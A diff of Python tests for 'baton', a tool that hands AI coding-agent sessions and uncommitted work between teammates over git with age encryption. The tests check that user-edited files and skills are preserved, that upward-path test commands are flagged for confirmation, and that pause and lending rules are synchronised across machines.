+                mock.patch.object(baton, "sgit", return_value="c" * 40), mock.patch.object(baton, "setup_hints", return_value=[]), \
+                mock.patch.object(baton, "load_config", return_value={"remote": "origin"}), \
+                mock.patch.object(baton, "remote_url", return_value=None):
+            for name in ("changes.patch", "transcript.jsonl", "brief.md"):
+                with self.subTest(name=name), tempfile.TemporaryDirectory() as d:
+                    (Path(d) / "handoff.json").write_text(json.dumps(        # as baton wrote it before 0.12
+                        {"format": "baton.handoff/v1", "files": ["handoff.json", name]}), encoding="utf-8")
+                    (Path(d) / name).write_text("my edits", encoding="utf-8")
+                    with self.assertRaises(baton.BatonError) as e:
+                        baton.write_package(Path(d), "store", "ref", meta, "leo", "hi", d)
+                    self.assertIn(name, str(e.exception))
+                    self.assertEqual((Path(d) / name).read_text(encoding="utf-8"), "my edits")
+                    self.assertEqual({x.name for x in Path(d).iterdir()}, {"handoff.json", name})
+
+    def test_export_never_replaces_a_handoff_json_you_edited(self):
+        def without_own_hash(text):             # as 0.12 and 0.12.1 wrote it
+            pkg = json.loads(text)
+            pkg.pop("self_digest", None)
+            return json.dumps(pkg, indent=2) + "\n"
+        edits = {"a value": lambda t: t.replace('"to": "eli"', '"to": "sam"'),
+                 "a new key": lambda t: t.replace("{\n", '{\n  "my_note": "keep this",\n', 1),
+                 "a repeated key": lambda t: t.replace('  "to": "eli"', '  "to": "my note",\n  "to": "eli"'),
+                 "a file's hash": lambda t: t.replace('"brief.md": "sha256:', '"brief.md": "sha256:0'),
+                 "layout only": lambda t: json.dumps(json.loads(t)),
+                 "line ends only": lambda t: t.replace("\n", "\r\n"),
+                 "not JSON any more": lambda t: t + "my note\n",
+                 "edited in a package from 0.12": lambda t: without_own_hash(t).replace('"to": "eli"', '"to": "sam"')}
+        meta = {"from": "leo", "to": "eli", "code": None, "session": None}
+        with mock.patch.object(baton, "briefing_markdown", return_value="talk"), \
+                mock.patch.object(baton, "sgit", return_value="c" * 40), mock.patch.object(baton, "setup_hints", return_value=[]), \
+                mock.patch.object(baton, "load_config", return_value={"remote": "origin"}), \
+                mock.patch.object(baton, "remote_url", return_value=None):
+            for name, edit in edits.items():
+                with self.subTest(edit=name), tempfile.TemporaryDirectory() as d:
+                    f = Path(d) / "handoff.json"
+                    baton.write_package(Path(d), "store", "ref", meta, "leo", "one", d)
+                    baton.write_package(Path(d), "store", "ref", meta, "leo", "two", d)     # unedited: replaced
+                    self.assertEqual((Path(d) / "brief.md").read_bytes(), b"two\n")
+                    before = f.read_bytes()
+                    mine = edit(before.decode("utf-8")).encode("utf-8")
+                    self.assertNotEqual(mine, before)
+                    f.write_bytes(mine)
+                    with self.assertRaises(baton.BatonError) as e:
+                        baton.write_package(Path(d), "store", "ref", meta, "leo", "three", d)
+                    self.assertIn("handoff.json", str(e.exception))
+                    self.assertEqual(f.read_bytes(), mine)
+                    self.assertEqual((Path(d) / "brief.md").read_bytes(), b"two\n")
+
+    def test_setup_on_windows_repairs_a_statusline_that_already_chains_baton(self):
+        with tempfile.TemporaryDirectory() as d:
+            with mock.patch.object(baton, "CLAUDE_HOME", Path(d)), mock.patch.object(baton, "BATON_HOME", Path(d) / ".baton"), \
+                    mock.patch.object(baton, "ON_WINDOWS", True), mock.patch.object(baton, "SELF", "C:\\bin\\baton.exe"), \
+                    mock.patch.object(baton, "not_a_cache_copy", lambda x: x):
+                cfg = dict(baton.DEFAULTS, name="leo", chain_statusline="C:/bin/baton.exe statusline")
+                baton.install_claude(cfg)
+                self.assertIsNone(cfg["chain_statusline"])
+                cfg["chain_statusline"] = "npx ccusage statusline"      # your own stays
+                baton.install_claude(cfg)
+                self.assertEqual(cfg["chain_statusline"], "npx ccusage statusline")
+
+    def test_quotes_dont_hide_a_path_that_goes_up(self):
+        def compound(cmd):
+            return baton.rerun_command({"test": {"cmd": cmd}})[1]
+        for cmd in ('pytest "../tests"', "pytest 'tests/../x.py'", 'pytest --rootdir="../other"', 'pytest "."./tests',
+                    "pytest ..\\tests"):
+            self.assertIs(compound(cmd), True, cmd)
+        for cmd in ('pytest -k "a or b"', "npm test -- 'a..b'", 'go test "./..."'):
+            self.assertIs(compound(cmd), False, cmd)
+
+    def test_which_ordinary_test_commands_need_a_person(self):
+        def compound(cmd):
+            return baton.rerun_command({"test": {"cmd": cmd}})[1]
+        got = {c: compound(c) for c in ("go test ./...", "go test -run X ./pkg/...", "npm test -- a..b", "go test ../...",
+                                       "pytest ../tests", "./tests/a/../../x.sh")}
+        self.assertEqual(got, {"go test ./...": False, "go test -run X ./pkg/...": False, "npm test -- a..b": False,
+                               "go test ../...": True, "pytest ../tests": True, "./tests/a/../../x.sh": True})
+
+    def test_a_confirmation_from_an_older_baton_asks_again_only_for_another_port(self):
+        saved = ["git.example.com/team/app", "gitlab.com/team/app"]     # 0.12 left every port out
+        trusted = [u for u in ("https://git.example.com:8443/team/app.git", "https://gitlab.com/team/app.git",
+                               "ssh://git@gitlab.com:22/team/app.git", "git@gitlab.com:team/app.git")
+                   if baton.private_key(u) in saved]
+        self.assertEqual(trusted, ["https://gitlab.com/team/app.git", "ssh://git@gitlab.com:22/team/app.git",
+                                   "git@gitlab.com:team/app.git"])
+
+
+class YourOwnSkills(unittest.TestCase):
+    """The real commands in a throwaway HOME, with skills already where baton puts its own."""
+    MINE = "---\nname: %s\ndescription: my own\n---\n\nWrite HANDOFF.md, then hand off with baton if I ask.\n"
+
+    def setUp(self):
+        d = tempfile.TemporaryDirectory()
+        self.addCleanup(d.cleanup)
+        self.home = Path(d.name).resolve()
+        for tool in (".claude", ".gemini", ".codex", ".cursor"):
+            (self.home / tool).mkdir()
+        self.claude = {n: self.home / ".claude" / "skills" / n / "SKILL.md" for n in ("handoff", "pickup")}
+        self.agents = [self.home / p / "skills" / "baton" / "SKILL.md" for p in (".agents", ".gemini", ".cursor")]
+
+    def run_baton(self, *argv):
+        env = {k: v for k, v in os.environ.items() if not k.startswith(("BATON_", "CLAUDE", "CODEX_", "GEMINI_", "COPILOT_"))}
+        env.update(HOME=str(self.home), USERPROFILE=str(self.home), BATON_HOME=str(self.home / ".baton"),
+                   GIT_CONFIG_GLOBAL=os.devnull, BATON_DRY_SERVICE="1", BATON_NO_NOTIFY="1", PYTHONIOENCODING="utf-8")
+        p = subprocess.run([sys.executable, str(HERE.parent / "baton_cli.py")] + list(argv), cwd=str(self.home), env=env,
+                           stdin=subprocess.DEVNULL, stdout=subprocess.PIPE, stderr=subprocess.STDOUT, timeout=120)
+        out = p.stdout.decode("utf-8", "replace")
+        self.assertEqual(p.returncode, 0, out)
+        return out
+
+    def put(self, path, text):
+        path.parent.mkdir(parents=True, exist_ok=True)
+        path.write_text(text, encoding="utf-8")
+
+    def saved(self):
+        return [f.read_text(encoding="utf-8") for f in (self.home / ".baton" / "backups").glob("skills/*")]
+
+    def test_your_own_handoff_skill_survives_setup_install_and_uninstall(self):
+        mine = self.MINE % "handoff"
+        self.put(self.claude["handoff"], mine)
+        extra = self.claude["handoff"].with_name("template.md")
+        self.put(extra, "my template")
+        for argv in (["install"], ["setup", "--name", "leo", "--continue", "off"]):
+            out = self.run_baton(*argv)
+            self.assertEqual(self.claude["handoff"].read_text(encoding="utf-8"), mine, argv)
+            told = [x for x in out.splitlines() if str(self.claude["handoff"]) in x]
+            self.assertEqual(len(told), 1, out)
+            self.assertIn("`baton push`", told[0])
+            wired = [x for x in out.splitlines() if "/pickup" in x and ("skills  " in x or "statusline" in x)]
+            self.assertEqual(len(wired), 1, out)
+            self.assertNotIn("/handoff", wired[0])          # doesn't claim a /handoff it didn't install
+            self.assertIn("pull --info", self.claude["pickup"].read_text(encoding="utf-8"))
+        out = self.run_baton("uninstall")
+        self.assertIn(str(self.claude["handoff"]), out)
+        self.assertEqual((self.claude["handoff"].read_text(encoding="utf-8"), extra.read_text(encoding="utf-8")),
+                         (mine, "my template"))
+        self.assertFalse(self.claude["pickup"].parent.exists())
+        self.assertEqual(self.saved(), [])
+
+    def test_your_files_next_to_batons_skill_survive_uninstall(self):
+        self.run_baton("install")
+        notes = self.claude["pickup"].with_name("notes.md")
+        self.put(notes, "mine")
+        self.run_baton("uninstall")
+        self.assertEqual([p.name for p in notes.parent.iterdir()], ["notes.md"])
+        self.assertFalse(self.claude["handoff"].parent.exists())
+
+    def test_batons_older_or_edited_skill_is_updated_and_the_old_copy_kept(self):
+        self.run_baton("install")
+        now = {n: f.read_text(encoding="utf-8") for n, f in self.claude.items()}
+        self.assertNotIn("SKILL.md", self.run_baton("install"))     # nothing changed, nothing to say
+        self.assertEqual(self.saved(), [])
+        edited = now["handoff"] + "4. Always write the brief in German.\n"
+        self.put(self.claude["handoff"], edited)
+        out = self.run_baton("install")
+        self.assertEqual(self.claude["handoff"].read_text(encoding="utf-8"), now["handoff"])
+        self.assertEqual(self.saved(), [edited])
+        self.assertIn(str(self.home / ".baton" / "backups" / "skills"), out)
+        again = now["pickup"] + "4. Then run the tests.\n"
+        self.put(self.claude["pickup"], again)
+        out = self.run_baton("uninstall")
+        self.assertIn(str(self.home / ".baton" / "backups" / "skills"), out)
+        self.assertFalse(any(f.parent.exists() for f in self.claude.values()))
+        self.assertEqual(sorted(self.saved()), sorted([edited, again]))
+
+    def test_a_skill_that_cant_be_backed_up_is_left_and_you_are_told(self):
+        self.run_baton("install")
+        edited = self.claude["handoff"].read_text(encoding="utf-8") + "4. Always write the brief in German.\n"
+        self.put(self.claude["handoff"], edited)
+        self.put(self.home / ".baton" / "backups" / "skills", "a file where the folder should go")
+        for cmd in ("install", "uninstall"):
+            out = self.run_baton(cmd)
+            self.assertNotIn("Traceback", out)
+            told = [x for x in out.splitlines() if str(self.claude["handoff"]) in x]
+            self.assertEqual(len(told), 1, out)
+            self.assertIn("couldn't back it up", told[0])
+            self.assertEqual(self.claude["handoff"].read_text(encoding="utf-8"), edited, cmd)
+
+    def test_the_guide_names_only_the_skills_that_are_batons(self):
+        self.put(self.claude["handoff"], self.MINE % "handoff")
+        self.run_baton("install")
+        for page in (("guide",), ("guide", "--all")):
+            out = self.run_baton(*page)
+            self.assertNotIn("/handoff", out)
+            self.assertIn("baton push", out)
+        self.assertIn("/pickup", self.run_baton("guide"))
+        self.claude["handoff"].unlink()
+        self.put(self.claude["pickup"], self.MINE % "pickup")
+        self.run_baton("install")
+        out = self.run_baton("guide")
+        self.assertIn("/handoff", out)
+        self.assertNotIn("/pickup", out)
+        self.assertIn("baton pull", out)
+        self.assertIn("/handoff", self.run_baton("guide", "--all"))
+
+    def test_the_pickup_skill_covers_your_own_other_computer(self):
+        self.run_baton("install")
+        text = self.claude["pickup"].read_text(encoding="utf-8")
+        self.assertIn("pull --mine", text)
+        self.assertIn(baton.SKILL_MARKS["pickup"], text)
+
+    def test_skills_from_the_first_release_are_still_batons(self):
+        # /pickup as 0.2.0 wrote it, and /handoff's lines that have changed since
+        self.put(self.claude["pickup"], """---
+name: pickup
+description: Take over a Claude Code session a teammate handed off with baton. Restores their branch and uncommitted changes and imports their conversation. Use when the user types /pickup or says to pick up or take over their partner's work.
+---
+
+Pick up a teammate's handoff with baton. Extra instructions from the user: $ARGUMENTS
+
+1. Run `/old/baton pull --info` (add `--from <name>` if the user named someone) and show the user what is waiting.
+""")
+        self.put(self.claude["handoff"], """---
+name: handoff
+description: Hand this Claude Code session and its uncommitted work to a teammate with baton
+---
+
+Hand this session off with baton. Extra instructions from the user: $ARGUMENTS
+
+2. Run `/old/baton push --brief <that file>`. Add `--to <name>` if the user named someone other than the default partner.
+""")
+        old = {n: f.read_text(encoding="utf-8") for n, f in self.claude.items()}
+        self.run_baton("install")
+        for n, f in self.claude.items():
+            self.assertNotIn("/old/baton", f.read_text(encoding="utf-8"), n)
+            self.put(f, old[n])
+        self.run_baton("uninstall")
+        self.assertFalse(any(f.parent.exists() for f in self.claude.values()))
+
+    def test_your_own_baton_skill_survives_connect_setup_and_remove(self):
+        mine = self.MINE % "baton"
+        for f in self.agents:
+            self.put(f, mine)
+        for argv in (["connect"], ["setup", "--name", "leo", "--continue", "off"], ["connect", "--remove"]):
+            out = self.run_baton(*argv)
+            for f in self.agents:
+                self.assertEqual(f.read_text(encoding="utf-8"), mine, argv)
+                self.assertIn(str(f), out)
+        self.assertEqual(self.saved(), [])
+
+    def test_an_edited_baton_skill_is_kept_when_connect_replaces_or_removes_it(self):
+        self.run_baton("connect")
+        now = [f.read_text(encoding="utf-8") for f in self.agents]
+        for argv in (["connect"], ["connect", "--remove"]):
+            for f, text in zip(self.agents, now):
+                self.put(f, text + "\nMine: %s %s\n" % (argv[-1], f.parent.parent.parent.name))
+            self.run_baton(*argv)
+            self.assertEqual([f.read_text(encoding="utf-8") for f in self.agents if f.exists()],
+                             now if argv == ["connect"] else [])
+        self.assertEqual(sorted(x.splitlines()[-1] for x in self.saved()),
+                         sorted("Mine: %s %s" % (a, t) for a in ("connect", "--remove") for t in (".agents", ".gemini", ".cursor")))
+
+    def test_update_passes_on_what_happened_to_a_skill(self):
+        app = self.home / "app"
+        (app / ".git").mkdir(parents=True)
+        done = mock.Mock(stdout="baton ▸ installed\nbaton ▸ updated /x/SKILL.md; your earlier copy is /y\n".encode("utf-8"))
+        said = []
+        with mock.patch.object(baton, "SELF", app / "baton"), mock.patch.object(baton, "say", lambda m="", **k: said.append(m)), \
+                mock.patch.object(baton, "git", side_effect=["aaa", "", "bbb"]), \
+                mock.patch.object(baton.subprocess, "run", return_value=done):
+            baton.cmd_update(argparse.Namespace())
+        self.assertEqual(said[1:], ["baton ▸ updated /x/SKILL.md; your earlier copy is /y"])
+
+
 class Windows(unittest.TestCase):
     """What native Windows needs, checked on every OS (the windows-latest CI job runs the real thing)."""
 
@@ -1398,6 +2068,1934 @@ class Windows(unittest.TestCase):
         self.assertFalse(baton.within(r"C:\Users\A\app2", r"C:\Users\A\app"))
 
 
+@unittest.skipUnless(shutil.which("age") and shutil.which("age-keygen"), "needs age")
+class SetupPublishesYourKey(unittest.TestCase):
+    """The real baton, git and age: people in throwaway homes sharing a local bare repo."""
+    SID = "11111111-0000-0000-0000-000000000100"
+
+    def setUp(self):
+        self.tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(self.tmp.cleanup)
+        self.d = Path(self.tmp.name).resolve()
+        self.bin = self.d / "bin"
+        self.bin.mkdir()
+        tools = [shutil.which(t) for t in ("git", "age", "age-keygen")]
+        if os.name == "nt":     # symlinks need extra rights there
+            self.path = os.pathsep.join(dict.fromkeys(os.path.dirname(t) for t in tools))
+        else:                   # no claude, codex or gh: nothing outside the sandbox gets asked
+            for t in tools:
+                os.symlink(t, str(self.bin / os.path.basename(t)))
+            self.path = str(self.bin)
+        self.remote = self.d / "app.git"
+        self.git(self.d, "init", "-q", "--bare", str(self.remote))
+        seed = self.d / "seed"
+        self.git(self.d, "init", "-q", str(seed))
+        (seed / "a.txt").write_text("one\n")
+        self.git(seed, "add", "-A")
+        self.git(seed, "commit", "-qm", "init")
+        self.git(seed, "push", "-q", str(self.remote), "HEAD:refs/heads/main")
+
+    def git(self, cwd, *args):
+        env = dict(os.environ, GIT_CONFIG_GLOBAL=os.devnull)
+        return subprocess.run(["git", "-c", "user.name=t", "-c", "user.email=t@t"] + list(args), cwd=str(cwd), env=env,
+                              check=True, capture_output=True, text=True, encoding="utf-8").stdout
+
+    def clone(self, home):
+        app = self.d / home / "app"
+        app.parent.mkdir()
+        self.git(self.d, "clone", "-q", "-b", "main", str(self.remote), str(app))
+        return app
+
+    def baton(self, cwd, *args, home=None, ok=True, input=None, **extra):
+        env = dict(baton.try_env(home or cwd.parent, encrypt=True), PATH=self.path, **extra)
+        stdin = {"input": input} if input else {"stdin": subprocess.DEVNULL}
+        p = subprocess.run([sys.executable, str(HERE.parent / "baton")] + list(args), cwd=str(cwd), env=env,
+                           capture_output=True, text=True, encoding="utf-8", timeout=120, **stdin)
+        if ok is not None:
+            self.assertEqual(p.returncode == 0, ok, p.stdout + p.stderr)
+        return p.stdout + p.stderr
+
+    def work(self, app, sid=SID):
+        """A session and an uncommitted file to hand off."""
+        s = app.parent / ".claude" / "projects" / baton.encode_project(str(app)) / (sid + ".jsonl")
+        s.parent.mkdir(parents=True)
+        s.write_text(json.dumps({"type": "user", "cwd": str(app), "sessionId": sid,
+                                 "message": {"role": "user", "content": "the secret plan"}}) + "\n", encoding="utf-8")
+        (app / "wip.txt").write_text("wip\n")
+
+    def policy(self, who):
+        return json.loads(self.git(self.d, "--git-dir=" + str(self.remote), "cat-file", "blob",
+                                   "refs/baton/%s/policy:policy.json" % who))
+
+    def session_files(self, who):
+        return self.git(self.d, "--git-dir=" + str(self.remote), "ls-tree", "--name-only", "refs/baton/%s/session" % who).split()
+
+    def has_session(self, app):
+        return bool(list((app.parent / ".claude" / "projects").glob("*/%s.jsonl" % self.SID)))
+
+    def test_two_people_who_answer_not_now_get_an_encrypted_first_handoff(self):
+        cory, dana = self.clone("cory"), self.clone("dana")
+        out = self.baton(cory, "setup", "--name", "cory", "--partner", "dana", "--continue", "off")
+        self.assertIn("your encryption key is on app", out)
+        self.baton(dana, "setup", "--name", "dana", "--partner", "cory")        # nobody there to answer
+        self.assertEqual([len(self.policy(w)["machines"]) for w in ("cory", "dana")], [1, 1])
+        self.work(cory)
+        out = self.baton(cory, "push", "--session", self.SID, "--preview")
+        self.assertIn("encrypted so only cory and dana can read it", out)
+        self.assertNotIn("NOT encrypted", out)
+        self.baton(cory, "push", "--session", self.SID, "--note", "first one", "--yes")
+        files = self.session_files("cory")
+        self.assertTrue([f for f in files if f.startswith("session.jsonl") and f.endswith(".age")], files)
+        self.assertFalse({"session.jsonl", "session.jsonl.gz"} & set(files), files)
+        self.baton(dana, "pull", "--from", "cory")
+        self.assertTrue(self.has_session(dana))
+
+    def test_pressing_enter_at_the_question_counts_as_not_shared(self):
+        with mock.patch.object(baton, "tty", return_value=True), mock.patch.object(baton, "say"), \
+                mock.patch("builtins.input", return_value=""):
+            self.assertFalse(baton.setup_continuation({"partner": "dana"}, argparse.Namespace(continue_=None)))
+
+    def test_setup_outside_a_repo_says_the_key_isnt_published(self):
+        cory = self.clone("cory")
+        out = self.baton(cory.parent, "setup", "--name", "cory", "--partner", "dana", "--continue", "off", home=cory.parent)
+        self.assertIn("your encryption key isn't on a repo yet", out)
+
+    def test_setup_never_publishes_to_a_repo_that_isnt_confirmed_private(self):
+        with mock.patch.object(baton, "private_enough", return_value=False), \
+                mock.patch.object(baton, "publish_policy") as pub, mock.patch.object(baton, "say"), \
+                mock.patch.object(baton, "load_config", return_value=dict(baton.DEFAULTS, name="cory")), \
+                mock.patch.object(baton, "save_config"), mock.patch.object(baton, "install_claude"), \
+                mock.patch.object(baton, "connect_targets", return_value=[]), \
+                mock.patch.object(baton, "repos_with_sessions", return_value=[]), \
+                mock.patch.object(baton, "find_git_root", return_value=self.d), \
+                mock.patch.object(baton, "remote_url", return_value="https://github.com/a/b"), \
+                mock.patch.object(baton, "my_age_key", return_value="age1x"), \
+                mock.patch.object(baton, "pickup_link", return_value=None):
+            baton.cmd_setup(argparse.Namespace(name=None, partner=None, pickup=None, cloud=False, no_fix=True, yes=False,
+                                               continue_="off"))
+        pub.assert_not_called()
+
+    def test_a_second_machine_adds_its_key_and_keeps_the_published_rules(self):
+        dana, desk = self.clone("dana"), self.clone("dana-desk")
+        self.baton(dana, "setup", "--name", "dana", "--partner", "cory")
+        self.baton(dana, "lend", "cory", "--runs-per-day", "1")
+        self.baton(dana, "lend", "--pause")
+        self.baton(desk, "setup", "--name", "dana", "--partner", "cory", "--continue", "off")
+        p = self.policy("dana")
+        self.assertEqual((p["paused"], p["lend"]["cory"]["runs_per_day"], len(p["machines"])), (True, 1, 2))
+
+    def publish_while(self, app, others, lend_paused_at=0, **kw):
+        """app's machine publishes dana's policy; each of `others` publishes just before one of its pushes lands."""
+        others, real, said = list(others), baton.write_bundle_commit, []
+
+        def write(*a, **k):
+            if others:
+                others.pop(0)()
+            return real(*a, **k)
+        cfg = dict(baton.DEFAULTS, name="dana", partner="cory", lend_paused_at=lend_paused_at)
+        with mock.patch.dict(os.environ, baton.try_env(app.parent), clear=True), \
+                mock.patch.object(baton, "BATON_HOME", app.parent / ".baton"), \
+                mock.patch.object(baton, "write_bundle_commit", side_effect=write), \
+                mock.patch.object(baton, "say", side_effect=lambda m="", err=False: said.append(m)):
+            baton.publish_policy(app, cfg, **kw)
+        return "\n".join(said)
+
+    def test_two_machines_publishing_at_once_both_keep_their_key(self):
+        setup = ("setup", "--name", "dana", "--partner", "cory", "--continue", "off")
+        first, second, third = self.clone("dana"), self.clone("dana-desk"), self.clone("dana-mini")
+        # Nothing published yet, then an existing policy that changes, with the other machine's new rules
+        out = self.publish_while(first, [lambda: self.baton(second, *setup)], key_only=True)
+        self.assertIn("your encryption key is on app", out)
+        self.assertEqual(len(self.policy("dana")["machines"]), 2)
+
+        def third_joins_and_pauses():
+            self.baton(third, *setup)
+            self.baton(third, "lend", "--pause")
+        self.publish_while(first, [third_joins_and_pauses], key_only=True)
+        p = self.policy("dana")
+        self.assertEqual((len(p["machines"]), p["paused"]), (3, True))
+
+    def test_a_policy_that_keeps_changing_is_left_alone_and_you_are_told(self):
+        first, second = self.clone("dana"), self.clone("dana-desk")
+        self.baton(second, "setup", "--name", "dana", "--partner", "cory", "--continue", "off")
+        other = [lambda n=n: self.baton(second, "lend", "cory", "--runs-per-day", str(n)) for n in (1, 2, 3)]
+        out = self.publish_while(first, other)
+        self.assertIn("couldn't share it on app", out)
+        p = self.policy("dana")
+        self.assertEqual((len(p["machines"]), p["lend"]["cory"]["runs_per_day"]), (1, 3))
+
+    def test_a_failed_fetch_doesnt_drop_your_other_machines_key(self):
+        first, second = self.clone("dana"), self.clone("dana-desk")
+        for app in (first, second):
+            self.baton(app, "setup", "--name", "dana", "--partner", "cory", "--continue", "off")
+        for want in ("couldn't share it on app", "shared with your teammates on app"):
+            with mock.patch.object(baton, "fetch_sessions", side_effect=baton.BatonError("offline")):
+                self.assertIn(want, self.publish_while(first, []))      # its copy is out of date, then up to date
+            self.assertEqual(len(self.policy("dana")["machines"]), 2)
+            self.baton(first, "inbox")                                  # fetches
+
+    def two_machines_first_one_paused(self):
+        dana, desk = self.clone("dana"), self.clone("dana-desk")
+        self.baton(dana, "setup", "--name", "dana", "--partner", "cory", "--continue", "off")
+        self.baton(dana, "lend", "cory", "--weekly", "10", "--runs-per-day", "1")
+        self.baton(dana, "lend", "--pause")
+        self.baton(desk, "setup", "--name", "dana", "--partner", "cory", "--continue", "off")
+        return dana, desk
+
+    def test_only_resume_lifts_a_pause_set_on_another_machine(self):
+        dana, desk = self.two_machines_first_one_paused()
+        out = self.baton(desk, "lend", "cory", "--runs-per-day", "2")
+        self.assertTrue(self.policy("dana")["paused"])
+        self.assertIn("baton lend --resume", out)
+        for args in (("lend", "eve", "--off"), ("lend", "--ceiling", "80"), ("cloud", "announce", "--for", "cory"),
+                     ("cloud", "unannounce"), ("setup", "--name", "dana", "--partner", "cory", "--continue", "cloud")):
+            self.baton(desk, *args)
+            self.assertTrue(self.policy("dana")["paused"], args)
+        self.assertNotIn("still paused", self.baton(desk, "lend", "--resume"))
+        self.assertFalse(self.policy("dana")["paused"])
+
+    def test_a_command_changes_only_its_own_rule_when_another_machine_set_the_others(self):
+        dana, desk = self.two_machines_first_one_paused()
+        self.baton(desk, "lend", "cory", "--runs-per-day", "2")
+        self.assertEqual(self.policy("dana")["lend"], {"cory": {"seven_day": 10, "runs_per_day": 2}})
+        self.baton(desk, "cloud", "announce", "--for", "cory")
+        self.baton(dana, "lend", "eve", "--off")
+        self.baton(dana, "lend", "--resume")
+        p = self.policy("dana")
+        self.assertEqual(p["lend"], {"cory": {"seven_day": 10, "runs_per_day": 2},
+                                     "eve": {"five_hour": 0, "seven_day": 0, "runs_per_day": 0}})
+        self.assertEqual((p["paused"], p["cloud_pr"], p["cloud_pr_from"], len(p["machines"])), (False, True, ["cory"], 2))
+        self.baton(dana, "cloud", "unannounce")
+        self.assertEqual((self.policy("dana")["cloud_pr"], self.policy("dana")["cloud_pr_from"]), (False, [baton.NOBODY]))
+
+    def test_a_pause_that_lands_while_you_publish_survives(self):
+        first, second = self.clone("dana"), self.clone("dana-desk")
+        for app in (first, second):
+            self.baton(app, "setup", "--name", "dana", "--partner", "cory", "--continue", "off")
+        self.publish_while(first, [lambda: self.baton(second, "lend", "--pause")],
+                           changed={"lend": {"cory": {"runs_per_day": 2}}})
+        p = self.policy("dana")
+        self.assertEqual((p["paused"], p["lend"]), (True, {"cory": {"runs_per_day": 2}}))
+
+    def test_the_newest_pause_or_resume_counts_whichever_machine_it_came_from(self):
+        dana, desk = self.two_machines_first_one_paused()
+        self.baton(desk, "lend", "--resume")
+        self.baton(dana, "cloud", "announce", "--for", "cory")      # dana's own config still says paused
+        self.assertFalse(self.policy("dana")["paused"])
+        self.assertIn("NOT shared", self.baton(dana.parent, "lend", "--pause", home=dana.parent))
+        self.baton(dana, "lend", "eve", "--off")                    # the pause that couldn't be shared goes along now
+        self.assertTrue(self.policy("dana")["paused"])
+
+    def test_resuming_after_an_older_baton_paused(self):
+        dana = self.clone("dana")
+        self.baton(dana, "setup", "--name", "dana", "--partner", "cory", "--continue", "off")
+        old = {"name": "dana", "ts": 1, "paused": True, "lend": {}, "default": {}, "machine": "0123456789"}
+        w = self.d / "older"
+        self.git(self.d, "init", "-q", str(w))
+        (w / "policy.json").write_text(json.dumps(old))
+        self.git(w, "add", "-A")
+        self.git(w, "commit", "-qm", "x")
+        self.git(w, "push", "-qf", str(self.remote), "HEAD:refs/baton/dana/policy")
+        self.assertIn("PAUSED", self.baton(dana, "lend", "eve", "--off"))
+        self.assertTrue(self.policy("dana")["paused"])
+        self.assertNotIn("PAUSED", self.baton(dana, "lend", "--resume"))
+        self.assertFalse(self.policy("dana")["paused"])
+
+    def test_a_pause_that_lands_while_you_resume_wins(self):
+        dana, desk = self.two_machines_first_one_paused()
+        resumed_at = time.time()
+
+        def pause_again():
+            self.baton(desk, "lend", "--pause")
+        out = self.publish_while(dana, [pause_again], changed={"paused": False}, lend_paused_at=resumed_at)
+        self.assertTrue(self.policy("dana")["paused"])
+        self.assertIn("still paused", out)
+        self.baton(dana, "lend", "--resume")
+        self.assertFalse(self.policy("dana")["paused"])
+
+    def test_rules_from_a_machine_without_an_encryption_key_are_kept_too(self):
+        dana, desk = self.clone("dana"), self.clone("dana-desk")
+        self.baton(dana, "setup", "--name", "dana", "--partner", "cory", "--continue", "off")
+        off = {"five_hour": 0, "seven_day": 0, "runs_per_day": 0}
+        with mock.patch.object(baton, "my_age_key", return_value=None):
+            self.publish_while(desk, [], changed={"lend": {"cory": off}})
+        for args in (("eve", "--off"), ("--ceiling", "80"), ("sam", "--weekly", "5")):
+            self.baton(dana, "lend", *args)
+            self.assertEqual(self.policy("dana")["lend"].get("cory"), off, args)
+
+    @unittest.skipIf(os.name == "nt", "baton watch needs macOS or Linux")
+    def test_the_watcher_obeys_a_pause_set_on_another_machine(self):
+        cory, dana, desk = self.clone("cory"), self.clone("dana"), self.clone("dana-desk")
+        for app, who, partner in ((cory, "cory", "dana"), (dana, "dana", "cory"), (desk, "dana", "cory")):
+            self.baton(app, "setup", "--name", who, "--partner", partner, "--continue", "off")
+        self.work(cory)
+        self.baton(cory, "push", "--session", self.SID, "--wake", "--yes")
+        watch = ("watch", "--once", "--dry-run", "--repo", str(desk))
+        self.assertIn("would start your Claude", self.baton(desk, *watch))
+        self.baton(dana, "lend", "--pause")
+        out = self.baton(desk, *watch)
+        self.assertIn("paused", out)
+        self.assertNotIn("would start", out)
+        self.baton(dana, "lend", "--resume")
+        self.assertIn("would start your Claude", self.baton(desk, *watch))
+        self.baton(desk, "lend", "--pause")                         # and the other way round
+        self.assertNotIn("would start", self.baton(desk, *watch))
+        self.baton(dana, "lend", "--resume")
+        self.assertIn("would start your Claude", self.baton(desk, *watch))
+        self.assertNotIn("PAUSED", self.baton(desk, "lend"))
+        self.baton(dana, "lend", "--pause")
+        self.baton(desk, "inbox")                                   # fetches
+        self.assertIn("PAUSED", self.baton(desk, "lend"))
+
+    @unittest.skipIf(os.name == "nt", "baton watch needs macOS or Linux")
+    def test_a_running_watcher_notices_a_changed_limit_and_a_resume(self):
+        cory, dana = self.clone("cory"), self.clone("dana")
+        self.baton(cory, "setup", "--name", "cory", "--partner", "dana", "--continue", "off")
+        self.baton(dana, "setup", "--name", "dana", "--partner", "cory", "--continue", "off")
+        self.work(cory)
+        self.baton(cory, "push", "--session", self.SID, "--wake", "--yes")
+        self.baton(dana, "lend", "--pause")
+        env = dict(baton.try_env(dana.parent, encrypt=True), PATH=self.path, BATON_TEST_FAST="1", PYTHONUNBUFFERED="1")
+        log = self.d / "watch.log"
+        with open(str(log), "w") as f:
+            p = subprocess.Popen([sys.executable, str(HERE.parent / "baton"), "watch", "--dry-run", "--interval", "1",
+                                  "--repo", str(dana)], cwd=str(dana), env=env, stdout=f, stderr=f, stdin=subprocess.DEVNULL)
+        self.addCleanup(p.wait)
+        self.addCleanup(p.kill)
+
+        def saw(text):
+            end = time.time() + 30
+            while time.time() < end and text not in log.read_text(encoding="utf-8"):
+                time.sleep(0.2)
+            self.assertIn(text, log.read_text(encoding="utf-8"))
+        saw("paused runs for teammates")
+        self.baton(dana, "lend", "cory", "--runs-per-day", "0")
+        self.baton(dana, "lend", "--resume")
+        saw("already had 0 run(s) today")
+        self.baton(dana, "lend", "cory", "--runs-per-day", "3")
+        saw("would start your Claude")
+
+    def test_with_one_machine_everything_set_on_it_is_shared(self):
+        """Also what was saved outside the repo, and so not shared at the time."""
+        dana = self.clone("dana")
+        self.baton(dana, "setup", "--name", "dana", "--partner", "cory", "--continue", "off")
